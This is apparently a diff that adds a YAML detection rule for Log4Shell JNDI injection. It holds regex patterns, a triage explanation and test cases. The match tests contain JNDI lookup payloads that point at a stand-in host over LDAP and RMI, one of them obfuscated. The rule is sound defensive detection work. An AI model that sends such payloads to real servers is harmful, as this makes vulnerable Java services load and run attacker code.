@@ -1,0 +1,23 @@
+id: log4shell
+name: Log4Shell / JNDI injection
+author: sensei0x01
+severity: critical
+owasp: [A05, A03]
+cwe: 917
+mitre: [T1190, T1059]
+where: [url, headers]
+meaning: Someone tried to make a Java logging library load and run code from their server.
+next_step: Look for outbound LDAP, RMI or DNS connections from the server, and check the Log4j version.
+
+patterns:
+  - '\$\{jndi:'
+  - '\$\{(?:lower|upper|env|sys|java|date|:)[^}]{0,60}\}?[^}]{0,60}(?:ndi|ldap|rmi|dns|\$\{)'
+
+tests:
+  match:
+    - '/?x=${jndi:ldap://evil.example/a}'
+    - '/?x=$%7Bjndi:rmi://evil.example/a%7D'
+    - '/?x=${${lower:j}ndi:ldap://evil.example/a}'
+  ignore:
+    - '/search?q=jndi+lookup+tutorial'
+    - '/price?c=${amount}'
